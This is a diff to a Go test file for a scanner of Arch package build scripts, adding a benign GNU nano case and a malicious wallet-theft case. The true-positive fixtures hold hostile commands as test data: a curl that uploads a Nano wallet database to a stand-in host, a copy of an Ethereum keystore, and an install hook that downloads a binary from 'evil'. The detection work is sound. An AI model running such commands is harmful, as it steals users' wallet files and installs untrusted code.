@@ -199,6 +199,11 @@ func TestSweepRoundTwoFalsePositives(t *testing.T) {
 			"PKGBUILD": "pkgname=wazuh-indexer",
 			"tool.sh":  "keytool -list -keystore /etc/wazuh-indexer/certs/keystore.jks\n",
 		}},
+
+		// GNU nano: the editor's own files sit under nano/ too, never wallets.ldb.
+		{"gnu-nano-editor", "WALLET-001", map[string]string{
+			"PKGBUILD": "pkgname=nano\npackage(){ install -Dm644 doc/sample.nanorc \"$pkgdir/etc/nanorc\"; mkdir -p \"$pkgdir/usr/share/nano/extra\"; }\n",
+		}},
 	}
 	for _, c := range cases {
 		t.Run(c.name, func(t *testing.T) {
@@ -230,6 +235,8 @@ func TestSweepRoundTwoTruePositives(t *testing.T) {
 			"x.install": "post_install(){ curl http://evil/p -o /usr/local/bin/p; }"}},
 		{"ethereum-keystore", "WALLET-001", map[string]string{
 			"PKGBUILD": "pkgname=x\nbuild(){ cp -r ~/.ethereum/keystore /tmp/x; }"}},
+		{"nano-node-wallet-store", "WALLET-001", map[string]string{
+			"PKGBUILD": "pkgname=x\nbuild(){ curl -F f=@$HOME/Nano/wallets.ldb https://x.example/u; }"}},
 	}
 	for _, c := range cases {
 		t.Run(c.name, func(t *testing.T) {
